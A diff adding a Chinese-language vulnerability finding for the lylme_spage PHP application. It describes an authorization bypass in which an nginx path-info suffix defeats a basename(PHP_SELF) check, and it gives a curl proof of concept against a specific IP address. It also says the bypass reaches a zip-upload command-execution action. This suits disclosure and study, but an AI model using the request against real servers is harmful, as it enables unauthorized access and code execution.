@@ -1,0 +1,12 @@
+原理：授权层（include.php 解码明文，v2.7.0 与 v2.8.0 字节级相同）对受保护脚本 ajax_theme.php/ajax_apply.php/ajax_link.php 的 -2 授权门实现为：
+  $script_name = basename($_SERVER['PHP_SELF']);
+  in_array(base64_encode($script_name), protected_scripts)
+nginx path-info 使 PHP_SELF 带 /xxx 尾段 → basename 失配 → 整段授权门跳过。
+
+复现：
+  curl -sS --noproxy '*' -H 'Host: www.qeeeu.cn' http://124.222.52.161/admin/ajax_link.php/x
+  → 200/52B login.php 重定向（仅剩 islogin）
+  对照直连 /admin/ajax_link.php → 200/172B code:-2
+
+对 POST submit=update（zip 上传命令执行链动作）同样生效。
+注意：v2.8.0 更新包（https://cdn.lylme.com/lylme_spage/releases/lylme_spage_v2.8.0_update.zip）include.php 与 v2.7.0 md5 相同（c70999f34cc89382e8ea00a62c6b99e7），admin/update.php 仍需登录，升级不改此缺陷。
